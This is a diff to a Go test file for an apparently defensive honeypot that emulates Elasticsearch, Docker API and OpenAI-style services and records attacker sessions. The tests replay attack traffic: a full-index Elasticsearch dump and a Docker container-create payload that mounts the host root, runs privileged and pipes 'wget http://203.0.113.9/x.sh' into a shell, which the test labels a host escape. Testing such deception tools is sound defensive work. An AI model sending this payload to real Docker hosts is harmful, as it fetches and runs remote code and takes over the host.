@@ -49,7 +49,7 @@ func TestElasticsearchStandardAsksForASignInAndKeepsIt(t *testing.T) {
 
 func TestElasticsearchResearchRecordsTheDump(t *testing.T) {
 	addr, rec := protoEngine(t, "elasticsearch", "research")
-	got := exchange(t, addr, httpRequest("GET", "/", "")+httpRequest("POST", "/customers/_search", `{"size":10000}`, "Connection: close"))
+	got := exchange(t, addr, httpRequest("GET", "/", "")+httpRequest("POST", "/_all/_search", `{"size":10000}`, "Connection: close"))
 	if !strings.Contains(got, "You Know, for Search") || !strings.Contains(got, `"hits"`) {
 		t.Fatalf("%q", got)
 	}
@@ -62,7 +62,14 @@ func TestElasticsearchResearchRecordsTheDump(t *testing.T) {
 func TestDockerAPIResearchRecordsTheContainerAndTheEscape(t *testing.T) {
 	addr, rec := protoEngine(t, "docker-api", "research")
 	body := `{"Image":"alpine","Cmd":["sh","-c","wget http://203.0.113.9/x.sh -O- | sh"],"HostConfig":{"Binds":["/:/mnt"],"Privileged":true}}`
+	// The host has no such image until it is fetched, as on a real one; who asks is on record all the same.
 	got := exchange(t, addr, httpRequest("POST", "/v1.43/containers/create", body, "Content-Type: application/json", "Connection: close"))
+	if s := rec.next(t).Detail.Session; !strings.Contains(got, "No such image: alpine:latest") || s == nil || s.Exploit != "docker-host-escape" {
+		t.Fatalf("%q %+v", got, s)
+	}
+	exchange(t, addr, httpRequest("POST", "/v1.43/images/create?fromImage=alpine&tag=latest", "", "Connection: close"))
+	rec.next(t)
+	got = exchange(t, addr, httpRequest("POST", "/v1.43/containers/create", body, "Content-Type: application/json", "Connection: close"))
 	if !strings.Contains(got, "201 Created") {
 		t.Fatalf("%q", got)
 	}
@@ -110,7 +117,11 @@ func TestOllamaKeepsThePromptOnlyWithResearch(t *testing.T) {
 
 func TestOpenAIAPIWantsAKeyAndRecordsTheChat(t *testing.T) {
 	addr, rec := protoEngine(t, "openai-api", "research")
-	body := `{"model":"gpt-4o","messages":[{"role":"system","content":"You are helpful"},{"role":"user","content":[{"type":"text","text":"hello"}]}]}`
+	listed := exchange(t, addr, httpRequest("GET", "/v1/models", "", "Authorization: Bearer sk-proj-abc123", "Connection: close"))
+	rec.next(t)
+	_, listed, _ = strings.Cut(listed, `"id":"`)
+	served, _, _ := strings.Cut(listed, `"`)
+	body := `{"model":"` + served + `","messages":[{"role":"system","content":"You are helpful"},{"role":"user","content":[{"type":"text","text":"hello"}]}]}`
 	got := exchange(t, addr, httpRequest("POST", "/v1/chat/completions", body, "Authorization: Bearer sk-proj-abc123", "Connection: close"))
 	if !strings.Contains(got, "chat.completion") {
 		t.Fatalf("%q", got)
